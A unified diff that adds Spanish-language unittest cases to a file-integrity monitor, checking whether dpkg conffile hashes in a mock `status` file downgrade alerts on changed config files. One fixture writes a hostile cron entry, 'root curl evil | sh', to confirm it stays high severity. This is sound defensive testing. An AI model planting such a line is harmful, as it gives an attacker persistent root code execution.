@@ -109,5 +109,97 @@ class CoincideConPaqueteTests(unittest.TestCase):
         self.assertFalse(pkgcheck.coincide_con_paquete(archivo, "sentinel", info))
 
 
+COINCIDE_ORIGINAL = fim.coincide_con_conffile
+
+
+class ConffilesTests(unittest.TestCase):
+    """Los archivos de configuración de los paquetes (md5 en dpkg `status`, no en los .md5sums) con un `status` simulado."""
+
+    def setUp(self):
+        self.e = Env()
+        self.addCleanup(self.e.close)
+        self.v = fim.Fim(self.e.cfg, self.e.alerter, self.e.allow)
+        self.d = self.e.dir
+        self.info = os.path.join(self.d, "dpkgx", "info"); os.makedirs(self.info)
+        self.status = os.path.join(self.d, "dpkgx", "status")
+        self.real = os.path.join(self.d, "raiz")
+        os.makedirs(os.path.join(self.real, "etc", "cron.d")); os.makedirs(os.path.join(self.real, "etc", "sentinel"))
+        pkgcheck._conf_cache.update(stamp=None, idx=None, dir=None)
+        self.addCleanup(pkgcheck._conf_cache.update, stamp=None, idx=None, dir=None)
+
+    def escribir(self, ruta, contenido):
+        with open(self.real + ruta, "wb") as f:
+            f.write(contenido)
+
+    def md5(self, b):
+        return hashlib.md5(b).hexdigest()
+
+    def poner_status(self, lineas):
+        with open(self.status, "w") as f:
+            f.write("Package: paq\nStatus: install ok installed\nConffiles:\n" + "".join(" " + l + "\n" for l in lineas) + "Description: x\n\nPackage: otro\nStatus: install ok installed\n")
+        pkgcheck._conf_cache.update(stamp=None, idx=None, dir=None)
+
+    def coincide(self, ruta):
+        """pkgcheck leyendo `status` simulado y el contenido desde la carpeta temporal."""
+        orig = pkgcheck._md5_de
+        with mock.patch.object(pkgcheck, "_md5_de", side_effect=lambda p: orig(self.real + p)), \
+                mock.patch.object(pkgcheck, "INFO_DIR", self.info), mock.patch.object(pkgcheck.coincide_con_conffile, "__defaults__", (self.info,)):
+            return COINCIDE_ORIGINAL(ruta)
+
+    def revisar(self, ruta, kind, actividad=True):
+        antes = {ruta: entrada()} if kind == "modified" else {}
+        despues = {ruta: entrada("b" * 64, 20, 2)}
+        core.atomic_write_json(self.v.path, {"created": core.iso(), "epoch": core.now(), "files": antes, "codigo_en": self.v._codigo_en()})
+        with mock.patch.object(fim, "snapshot", return_value=despues), mock.patch.object(self.v, "roots", return_value=[os.path.dirname(ruta)]), \
+                mock.patch.object(fim, "package_activity", return_value=actividad), mock.patch.object(pkgcheck, "is_pristine", return_value=False), \
+                mock.patch.object(fim, "coincide_con_conffile", side_effect=self.coincide):
+            return self.v.scan()
+
+    def test_conffile_identico_durante_actividad_de_paquetes_sale_info(self):
+        self.escribir("/etc/cron.d/paq", b"* * * * * root true\n")
+        self.poner_status([f"/etc/cron.d/paq {self.md5(b'* * * * * root true' + chr(10).encode())}"])
+        res = self.revisar("/etc/cron.d/paq", "modified")
+        self.assertEqual([(r["path"], r["sev"]) for r in res], [("/etc/cron.d/paq", "info")])
+
+    def test_conffile_modificado_conserva_su_gravedad(self):
+        self.escribir("/etc/cron.d/paq", b"* * * * * root curl evil | sh\n")
+        self.poner_status([f"/etc/cron.d/paq {self.md5(b'* * * * * root true' + chr(10).encode())}"])
+        res = self.revisar("/etc/cron.d/paq", "modified")
+        self.assertEqual([(r["path"], r["sev"]) for r in res], [("/etc/cron.d/paq", "high")])
+
+    def test_conffile_obsoleto_o_remove_on_upgrade_no_cuenta(self):
+        self.escribir("/etc/cron.d/paq", b"hola\n")
+        for marca in ("obsolete", "remove-on-upgrade"):
+            self.poner_status([f"/etc/cron.d/paq {self.md5(b'hola' + chr(10).encode())} {marca}"])
+            self.assertFalse(self.coincide("/etc/cron.d/paq"), marca)
+            res = self.revisar("/etc/cron.d/paq", "modified")
+            self.assertEqual([r["sev"] for r in res], ["high"], marca)
+        self.poner_status(["/etc/cron.d/paq newconffile"])
+        self.assertFalse(self.coincide("/etc/cron.d/paq"))
+
+    def test_sin_actividad_de_paquetes_no_se_rebaja_nada(self):
+        self.escribir("/etc/cron.d/paq", b"hola\n")
+        self.poner_status([f"/etc/cron.d/paq {self.md5(b'hola' + chr(10).encode())}"])
+        res = self.revisar("/etc/cron.d/paq", "modified", actividad=False)
+        self.assertEqual([(r["path"], r["sev"]) for r in res], [("/etc/cron.d/paq", "high")])
+
+    def test_etc_sentinel_nunca_aunque_status_lo_liste(self):
+        self.escribir("/etc/sentinel/sentinel.conf", b"x\n")
+        self.poner_status([f"/etc/sentinel/sentinel.conf {self.md5(b'x' + chr(10).encode())}"])
+        self.assertFalse(self.coincide("/etc/sentinel/sentinel.conf"))
+        res = self.revisar("/etc/sentinel/sentinel.conf", "modified")
+        self.assertEqual([r["sev"] for r in res], ["high"])
+
+    def test_la_cache_se_rehace_cuando_apt_cambia_status(self):
+        self.escribir("/etc/cron.d/paq", b"hola\n")
+        md5 = self.md5(b"hola" + chr(10).encode())
+        self.poner_status(["/etc/cron.d/otro " + md5])
+        self.assertEqual(pkgcheck.conffiles(self.info), {"/etc/cron.d/otro": md5})
+        self.assertIs(pkgcheck.conffiles(self.info), pkgcheck.conffiles(self.info))             # misma marca: no se vuelve a leer
+        self.poner_status(["/etc/cron.d/paq " + md5])
+        os.utime(self.status, ns=(1, os.stat(self.status).st_mtime_ns + 10**9))
+        self.assertEqual(pkgcheck.conffiles(self.info), {"/etc/cron.d/paq": md5})
+
+
 if __name__ == "__main__":
     unittest.main()
